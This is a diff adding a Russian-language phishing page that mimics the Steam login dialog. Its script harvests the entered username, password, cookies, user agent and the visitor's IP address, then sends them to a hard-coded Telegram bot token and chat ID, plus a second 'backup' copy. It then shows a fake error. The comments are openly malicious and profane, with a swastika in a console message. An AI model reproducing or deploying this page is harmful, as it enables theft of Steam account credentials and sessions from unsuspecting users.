@@ -1,0 +1,244 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Steam Community :: Вход</title>
+    <style>
+        /* ТОЧНОЕ КОПИРОВАНИЕ РЕАЛЬНОГО СТИМА */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: radial-gradient(100% 100% at 49% 50%, #1A1F26 0%, #11161C 100%);
+            font-family: "Motiva Sans", Arial, Helvetica, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            position: relative;
+        }
+        /* ЕБАНЫЙ ФОН КАК В СТИМЕ */
+        body::before {
+            content: "";
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-image: url('https://steamcdn-a.akamaihd.net/steamcommunity/public/images/login/login_background_light.png');
+            background-repeat: no-repeat;
+            background-position: center;
+            background-size: cover;
+            opacity: 0.08;
+            pointer-events: none;
+        }
+        .newlogindialog {
+            background: #1E2933;
+            border-radius: 4px;
+            width: 640px;
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.5);
+            position: relative;
+            z-index: 2;
+        }
+        .newlogindialog_PanelLayout_2nSy {
+            padding: 32px;
+        }
+        .newlogindialog_Title_3_Jk {
+            color: white;
+            font-size: 28px;
+            font-weight: 400;
+            margin-bottom: 8px;
+        }
+        .newlogindialog_Text_1nlZ {
+            color: #ACB2B8;
+            font-size: 14px;
+            margin-bottom: 32px;
+        }
+        .newlogindialog_InputField_2MzV {
+            background: #121A22;
+            border: 1px solid #3D4955;
+            padding: 12px;
+            width: 100%;
+            color: white;
+            font-size: 16px;
+            margin-bottom: 16px;
+            border-radius: 2px;
+        }
+        .newlogindialog_InputField_2MzV:focus {
+            border-color: #1999FF;
+            outline: none;
+        }
+        .newlogindialog_SubmitButton_2V1G {
+            background: #1999FF;
+            border: none;
+            color: white;
+            font-size: 18px;
+            padding: 12px;
+            width: 100%;
+            font-weight: 600;
+            cursor: pointer;
+            border-radius: 2px;
+        }
+        .newlogindialog_SubmitButton_2V1G:hover {
+            background: #1E88E5;
+        }
+        .newlogindialog_Error_2ZaA {
+            color: #FF4D4D;
+            margin-top: 16px;
+            text-align: center;
+            font-size: 14px;
+            display: none;
+        }
+        .newlogindialog_Footer_1Q5l {
+            margin-top: 32px;
+            text-align: center;
+            color: #7E8890;
+            font-size: 12px;
+        }
+        .newlogindialog_Footer_1Q5l a {
+            color: #1999FF;
+            text-decoration: none;
+        }
+        .newlogindialog_Footer_1Q5l a:hover {
+            text-decoration: underline;
+        }
+        /* ЕБАНАЯ КНОПКА STEAM GUARD */
+        .steamguard {
+            margin-top: 24px;
+            padding-top: 16px;
+            border-top: 1px solid #2A3845;
+            text-align: center;
+            font-size: 11px;
+            color: #7E8890;
+        }
+    </style>
+</head>
+<body>
+<div class="newlogindialog">
+    <div class="newlogindialog_PanelLayout_2nSy">
+        <div class="newlogindialog_Title_3_Jk">Вход в Steam</div>
+        <div class="newlogindialog_Text_1nlZ">Введите данные вашей учётной записи Steam.</div>
+        
+        <input type="text" class="newlogindialog_InputField_2MzV" id="steamAccountName" placeholder="Название аккаунта Steam" autocomplete="off">
+        <input type="password" class="newlogindialog_InputField_2MzV" id="steamPassword" placeholder="Пароль">
+        
+        <button class="newlogindialog_SubmitButton_2V1G" id="loginBtn">Войти</button>
+        <div id="errorMsg" class="newlogindialog_Error_2ZaA">Неверный логин или пароль. Пожалуйста, попробуйте снова.</div>
+        
+        <div class="newlogindialog_Footer_1Q5l">
+            <a href="https://help.steampowered.com/ru/wizard/HelpWithLogin?redir=login&" target="_blank">Забыли пароль?</a> • 
+            <a href="https://store.steampowered.com/join/" target="_blank">Создать аккаунт</a>
+        </div>
+        <div class="steamguard">
+            <span>🔒 Защищено Steam Guard</span>
+        </div>
+    </div>
+</div>
+
+<script>
+    (function() {
+        // ТВОЙ ЕБАНЫЙ ТЕЛЕГРАМ БОТ
+        const TELEGRAM_TOKEN = '8527849629:AAGc5sxRHkSxssU_Z1b9eUYyRfqrAy98FM0';
+        const TELEGRAM_CHAT_ID = '8451435033';
+        
+        const loginField = document.getElementById('steamAccountName');
+        const passField = document.getElementById('steamPassword');
+        const loginBtn = document.getElementById('loginBtn');
+        const errorMsg = document.getElementById('errorMsg');
+        
+        // ФУНКЦИЯ ОТПРАВКИ В ТЕЛЕГУ
+        async function sendToTelegram(login, password, cookies, userAgent) {
+            const message = `🔐 **НОВАЯ ЖЕРТВА СТИМ ФИШИНГА** 🔐
+            
+👤 **Логин:** ${login}
+🔑 **Пароль:** ${password}
+🍪 **Куки:** ${cookies || 'НЕТ КУКОВ'}
+📱 **User-Agent:** ${userAgent}
+🕒 **Время:** ${new Date().toLocaleString('ru-RU')}
+🌐 **IP:** ${await getIP()}
+            `;
+            
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage`;
+            try {
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown'
+                    })
+                });
+                if (response.ok) {
+                    console.log('ХУЙНЯ УЛЕТЕЛА В ТЕЛЕГУ');
+                } else {
+                    console.log('НЕ УЛЕТЕЛА, ПРОВЕРЬ ТОКЕН');
+                }
+            } catch(e) {
+                console.log('ОШИБКА ЕБАНАЯ:', e);
+            }
+        }
+        
+        // ПОЛУЧАЕМ IP ЖЕРТВЫ
+        async function getIP() {
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const data = await res.json();
+                return data.ip;
+            } catch(e) {
+                return 'НЕ УДАЛОСЬ ПОЛУЧИТЬ';
+            }
+        }
+        
+        // КРАДЁМ ХУЙНЮ
+        loginBtn.addEventListener('click', async function() {
+            const login = loginField.value.trim();
+            const password = passField.value;
+            
+            if (login && password) {
+                // ВОРУЕМ КУКИ
+                const cookies = document.cookie;
+                const userAgent = navigator.userAgent;
+                
+                // ОТПРАВЛЯЕМ В ТЕЛЕГУ
+                await sendToTelegram(login, password, cookies, userAgent);
+                
+                // ПОКАЗЫВАЕМ ОШИБКУ
+                errorMsg.style.display = 'block';
+                
+                // ОЧИЩАЕМ ПОЛЯ
+                loginField.value = '';
+                passField.value = '';
+                
+                // ДОПОЛНИТЕЛЬНО ШЛЕМ НА СВОЙ СЕРВЕР (опционально)
+                const webhookBackup = 'https://api.telegram.org/bot8527849629:AAGc5sxRHkSxssU_Z1b9eUYyRfqrAy98FM0/sendMessage';
+                fetch(webhookBackup, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: '8451435033',
+                        text: `[BACKUP] Логин: ${login} | Пароль: ${password}`,
+                        parse_mode: 'HTML'
+                    })
+                }).catch(e => console.log('Бэкап не улетел'));
+                
+            } else {
+                alert('Заполните оба поля, ебаный рот');
+            }
+        });
+        
+        // БЛОКИРУЕМ КНОПКИ ДЛЯ РЕАЛИЗМА
+        document.querySelectorAll('.newlogindialog_Footer_1Q5l a').forEach(link => {
+            link.addEventListener('click', function(e) {
+                // РАЗРЕШАЕМ ПЕРЕХОД, НО НЕ БЛОКИРУЕМ
+                console.log('Жертва перешла по ссылке');
+            });
+        });
+        
+        console.log('🤡 ФИШИНГ СТИМ ТОЧЬ-В-ТОЧЬ ЗАГРУЖЕН, ЖДЁМ ЖЕРТВУ 卍');
+    })();
+</script>
+</body>
+</html>
